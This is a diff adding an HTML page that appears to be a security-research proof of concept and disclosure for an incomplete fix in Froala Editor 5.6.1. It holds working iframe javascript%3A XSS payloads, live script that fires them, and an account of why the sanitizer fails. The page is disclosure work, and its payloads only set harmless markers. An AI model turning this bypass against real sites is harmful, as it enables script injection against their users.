@@ -1,0 +1,243 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Public follow-up PoC: Froala Editor 5.6.1 blocks the original payload but remains bypassable with a pre-encoded colon.">
+  <link rel="canonical" href="https://serial.experiments.network/security/froala-5.6.1-encoded-colon-bypass/">
+  <title>Froala 5.6.1 — encoded-colon bypass</title>
+  <style>
+    :root { color-scheme: dark; font-family: ui-monospace, SFMono-Regular, Consolas, monospace; color: #d8cbb0; background: #0a0a0a; }
+    * { box-sizing: border-box; }
+    body { margin: 0; }
+    main { width: min(1100px, calc(100% - 32px)); margin: 44px auto 56px; }
+    .eyebrow { margin: 0 0 10px; color: #d2738a; font-size: 0.8rem; letter-spacing: 0.08em; text-transform: uppercase; }
+    h1 { margin: 0; color: #f08ca3; font-size: clamp(1.5rem, 4vw, 2.25rem); line-height: 1.2; }
+    h2 { margin: 0 0 10px; color: #f08ca3; font-size: 1rem; }
+    h3 { margin: 0 0 8px; color: #ffb3c7; font-size: 0.92rem; }
+    p, li { line-height: 1.6; }
+    a { color: #e08ba0; }
+    .lead { max-width: 88ch; color: #c1b492; }
+    .warning { margin: 22px 0; padding: 12px 14px; border-left: 3px solid #d2738a; background: #1a1418; }
+    .repo-cta { display: block; margin: 20px 0 0; padding: 17px 20px; border: 2px solid #f08ca3; border-radius: 4px; background: #26151c; color: #f8e9ee; text-decoration: none; }
+    .repo-cta strong { display: block; color: #ffb3c7; font-size: 1.15rem; line-height: 1.3; }
+    .repo-cta span { display: block; margin-top: 7px; overflow-wrap: anywhere; font-size: 0.94rem; }
+    .repo-cta:hover { background: #351924; }
+    .panel { margin-top: 22px; padding: 20px; border: 1px solid #3a3034; background: #141011; }
+    .modes { display: flex; flex-wrap: wrap; gap: 10px; margin-bottom: 14px; }
+    .modes a { padding: 6px 10px; border: 1px solid #5b4650; text-decoration: none; }
+    .modes a[aria-current="true"] { border-color: #d2738a; color: #f08ca3; }
+    .license-note { margin: 14px 0 0; padding: 10px 12px; border: 1px dashed #5b4650; color: #c1b492; font-size: 0.84rem; line-height: 1.55; }
+    .license-note strong { color: #f08ca3; }
+    .tests { display: grid; grid-template-columns: repeat(auto-fit, minmax(430px, 1fr)); gap: 16px; }
+    .test { padding: 16px; border: 1px solid #3a3034; background: #100d0e; }
+    .test code { color: #ffd0dc; }
+    .editor { min-height: 130px; margin: 12px 0; background: #fff; color: #172033; }
+    .result { margin: 10px 0 0; padding: 10px 12px; border: 1px solid #3a3034; font-size: 0.84rem; line-height: 1.5; }
+    .blocked { border-color: #4d7d5d; color: #9fe0b5; }
+    .bypassed { border-color: #a83e58; color: #ffb3c7; }
+    .muted { color: #8c7c66; font-size: 0.88rem; }
+    table { width: 100%; margin: 14px 0 0; border-collapse: collapse; font-size: 0.84rem; }
+    th, td { padding: 7px 8px; border: 1px solid #3a3034; text-align: left; vertical-align: top; }
+    th { width: 150px; color: #a5947c; font-weight: 600; }
+    td { word-break: break-all; }
+    pre { overflow-x: auto; padding: 10px; border: 1px solid #3a3034; background: #0d0b0c; white-space: pre-wrap; word-break: break-all; }
+    .guard { margin: 0; padding-left: 22px; }
+    .guard li { margin-bottom: 8px; }
+    .footer-note { margin-top: 26px; color: #8c7c66; font-size: 0.82rem; }
+    @media (max-width: 620px) { .tests { grid-template-columns: 1fr; } main { margin-top: 28px; } }
+  </style>
+</head>
+<body>
+<main>
+  <p class="eyebrow">Security research · follow-up PoC</p>
+  <h1>Froala 5.6.1: incomplete fix for iframe <code>javascript:</code> URL handling</h1>
+  <p class="lead">
+    Froala 5.6.1 blocks the original <code>javascript://</code> payload. The new script-scheme
+    check only matches a literal colon, so pre-encoding the colon as <code>%3A</code> survives
+    sanitization and is decoded back to <code>://</code> by <code>html.set()</code>.
+  </p>
+  <p class="muted">
+    This is a separate follow-up to
+    <a href="https://serial.experiments.network/security/froala-iframe-javascript-url-bypass/">the original 3.2.0–5.6.0 advisory</a>.
+  </p>
+
+  <div class="warning">
+    <strong>Benign demonstration.</strong> The payload only writes local marker properties.
+    It reads no cookies, storage, tokens, or personal data and sends no network callback.
+    Use only on systems you own or are explicitly authorized to test. Froala is loaded from
+    jsDelivr and is not redistributed here.
+  </div>
+
+  <a class="repo-cta" href="https://github.com/Andoreatta/froala-5.6.1-encoded-colon-bypass" target="_blank" rel="noopener">
+    <strong>Source code, setup, full matrix &amp; technical notes on GitHub →</strong>
+    <span>github.com/Andoreatta/froala-5.6.1-encoded-colon-bypass</span>
+  </a>
+
+  <section class="panel" aria-labelledby="demo-title">
+    <h2 id="demo-title">Side-by-side test</h2>
+    <div class="modes">
+      <a id="mode-on" href="?dp=on">DOMPurify ON</a>
+      <a id="mode-off" href="?dp=off">DOMPurify OFF</a>
+    </div>
+
+    <p class="license-note">
+      <strong>No Froala license key is configured.</strong> The licensing notice does not disable
+      editor initialization or <code>html.set()</code>. Both test cases run with
+      <code>htmlExecuteScripts: false</code>.
+    </p>
+
+    <div class="tests">
+      <article class="test">
+        <h3>Original payload — expected blocked</h3>
+        <code>&lt;iframe src="javascript://%0aparent.__poc_old=1"&gt;&lt;/iframe&gt;</code>
+        <div id="editor-old" class="editor"></div>
+        <div id="old-result" class="result">running…</div>
+      </article>
+
+      <article class="test">
+        <h3>Encoded colon — follow-up bypass</h3>
+        <code>&lt;iframe src="javascript%3A//%0atop.__poc_new=1"&gt;&lt;/iframe&gt;</code>
+        <div id="editor-new" class="editor"></div>
+        <div id="new-result" class="result">running…</div>
+      </article>
+    </div>
+
+    <table aria-label="Comparison result">
+      <tbody>
+        <tr><th>Original marker</th><td id="old-marker">running…</td></tr>
+        <tr><th>Encoded marker</th><td id="new-marker">running…</td></tr>
+        <tr><th>Original iframe src</th><td id="old-src">running…</td></tr>
+        <tr><th>Encoded iframe src</th><td id="new-src">running…</td></tr>
+      </tbody>
+    </table>
+  </section>
+
+  <section class="panel">
+    <h2>Why the 5.6.1 guard fails</h2>
+    <ol class="guard">
+      <li><code>hasScriptScheme()</code> strips controls and checks for a literal <code>javascript:</code>; <code>javascript%3A//…</code> returns false.</li>
+      <li>The new IFRAME/EMBED post-filter also checks the raw value for a literal scheme; the encoded colon survives.</li>
+      <li><code>sanitizeURL()</code> preserves the pre-existing <code>%3A</code> escape.</li>
+      <li>DOMPurify receives the encoded URL with <code>ALLOW_UNKNOWN_PROTOCOLS: true</code> and leaves it intact.</li>
+      <li><code>html.set()</code> runs <code>replace(/%3A\/\//g, "://")</code> after sanitization, recreating the executable scheme, then assigns it via <code>innerHTML</code>.</li>
+    </ol>
+    <pre>minimal bypass:
+&lt;iframe src="javascript%3A//%0atop.__poc_new=1"&gt;</pre>
+    <p class="muted">
+      Confirmed in packaged and core builds, with DOMPurify off, global, and explicit.
+      The original literal-colon payload leaves <code>&lt;iframe&gt;&lt;/iframe&gt;</code> with its
+      <code>src</code> removed. Full evidence: <a href="https://github.com/Andoreatta/froala-5.6.1-encoded-colon-bypass">repository</a>.
+    </p>
+  </section>
+
+  <p class="footer-note">
+    Follow-up CVE pending. This page does not assert a fix for 5.6.1; the original CVE remains
+    3.2.0–5.6.0. Credit: Lucas Andreatta.
+  </p>
+</main>
+
+<script>
+(async () => {
+  const params = new URLSearchParams(location.search);
+  const useDp = params.get('dp') !== 'off';
+  const oldPayload = '<iframe src="javascript://%0aparent.__poc_old=1"></iframe>';
+  const newPayload = '<iframe src="javascript%3A//%0atop.__poc_new=1"></iframe>';
+  const cdn = 'https://cdn.jsdelivr.net/npm';
+  const text = (id, value) => { document.getElementById(id).textContent = String(value); };
+
+  document.getElementById('mode-on').setAttribute('aria-current', String(useDp));
+  document.getElementById('mode-off').setAttribute('aria-current', String(!useDp));
+
+  function loadScript(src) {
+    return new Promise((resolve, reject) => {
+      const script = document.createElement('script');
+      script.src = src;
+      script.onload = resolve;
+      script.onerror = () => reject(new Error('Failed to load ' + src));
+      document.head.appendChild(script);
+    });
+  }
+
+  function mount(selector, options) {
+    return new Promise((resolve, reject) => {
+      try {
+        new FroalaEditor(selector, {
+          ...options,
+          events: {
+            initialized() { resolve(this); }
+          }
+        });
+      } catch (error) {
+        reject(error);
+      }
+    });
+  }
+
+  function frameSrc(selector) {
+    const frame = document.querySelector(selector + ' iframe');
+    return frame ? frame.getAttribute('src') : null;
+  }
+
+  const css = document.createElement('link');
+  css.rel = 'stylesheet';
+  css.href = cdn + '/froala-editor@5.6.1/css/froala_editor.pkgd.min.css';
+  document.head.appendChild(css);
+
+  try {
+    if (useDp) await loadScript(cdn + '/dompurify@3.5.0/dist/purify.min.js');
+    await loadScript(cdn + '/froala-editor@5.6.1/js/froala_editor.pkgd.min.js');
+
+    const shared = {
+      htmlExecuteScripts: false,
+      heightMin: 120,
+      toolbarButtons: [['bold', 'italic', 'underline'], ['insertLink', 'undo', 'redo']]
+    };
+    if (useDp) shared.DOMPurify = window.DOMPurify;
+
+    window.__poc_old = undefined;
+    window.__poc_new = undefined;
+    const [oldEditor, newEditor] = await Promise.all([
+      mount('#editor-old', shared),
+      mount('#editor-new', shared)
+    ]);
+
+    oldEditor.html.set(oldPayload);
+    newEditor.html.set(newPayload);
+    await new Promise((resolve) => setTimeout(resolve, 900));
+
+    const result = {
+      dompurify: typeof window.DOMPurify,
+      dompurifyVersion: window.DOMPurify?.version ?? null,
+      old: { marker: window.__poc_old ?? null, src: frameSrc('#editor-old') },
+      new: { marker: window.__poc_new ?? null, src: frameSrc('#editor-new') }
+    };
+    window.__poc561Result = result;
+
+    text('old-marker', result.old.marker === 1 ? '1 — executed' : 'not executed');
+    text('new-marker', result.new.marker === 1 ? '1 — executed' : 'not executed');
+    text('old-src', result.old.src ?? 'no src attribute / no javascript iframe');
+    text('new-src', result.new.src ?? 'no src attribute / no javascript iframe');
+
+    const oldResult = document.getElementById('old-result');
+    oldResult.textContent = result.old.marker === 1
+      ? 'Unexpected: the original payload executed.'
+      : 'Blocked: the new post-filter removed the iframe src.';
+    oldResult.className = 'result ' + (result.old.marker === 1 ? 'bypassed' : 'blocked');
+
+    const newResult = document.getElementById('new-result');
+    newResult.textContent = result.new.marker === 1
+      ? 'Bypass confirmed: the encoded-colon payload executed in the top page origin.'
+      : 'Encoded payload did not execute in this browser.';
+    newResult.className = 'result ' + (result.new.marker === 1 ? 'bypassed' : 'blocked');
+
+    console.log('[Froala 5.6.1 PoC]', result);
+  } catch (error) {
+    text('old-result', error.message);
+    text('new-result', error.message);
+    console.error('[Froala 5.6.1 PoC]', error);
+  }
+})();
+</script>
+</body>
+</html>
